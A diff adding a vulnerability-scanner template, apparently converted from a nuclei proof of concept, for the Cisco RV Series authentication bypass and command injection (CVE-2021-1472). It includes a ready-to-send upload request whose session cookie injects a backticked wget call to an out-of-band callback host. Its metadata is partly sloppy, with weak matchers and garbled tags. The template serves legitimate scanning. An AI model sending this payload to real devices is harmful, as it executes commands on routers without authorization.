@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-13245'
+Name: 'Cisco Small Business RV Series - Authentication Bypass and Command Injection'
+CVEId: 'CVE-2021-1472'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/upload'
+    Headers: |-
+      Cookie: sessionid='`wget http://{{interactsh-url}}`'
+      Authorization: QUt6NkpTeTE6dmk4cW8=
+      Content-Type: multipart/form-data; boundary=---------------------------392306610282184777655655237536
+    PostData: |-
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="option"
+      
+      5NW9Cw1J
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="destination"
+      
+      J0I5k131j2Ku
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="file.path"
+      
+      EKsmqqg0
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="file"; filename="config.xml"
+      Content-Type: application/xml
+      
+      qJ57CM9
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="filename"
+      
+      JbYXJR74n.xml
+      -----------------------------392306610282184777655655237536
+      Content-Disposition: form-data; name="GXbLINHYkFI"
+      
+      <input><fileType>configuration</fileType><source><location-url>FILE://Configuration/config.xml</location-url></source><destination><config-type>config-running</config-type></destination></input>
+      -----------------------------392306610282184777655655237536--
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      http
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      "jsonrpc":
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Cisco Small Business RV Series - Authentication Bypass and Command Injection
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25939），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-25939）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=125939
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Cisco Small Business RV Series - Authentication Bypass and Command Injection
+    Description: |
+      【语料描述】Cisco Small Business RV Series - Authentication Bypass and Command Injection
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-25939），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：c,v,e,,,c,v,e,2
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-25939）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cisco Small Business RV Series - Authentication Bypass and Command Injection
+    Description: |
+      [Corpus] Cisco Small Business RV Series - Authentication Bypass and Command Injection (xsssql aid-25939). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: c,v,e,,,c,v,e,2.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
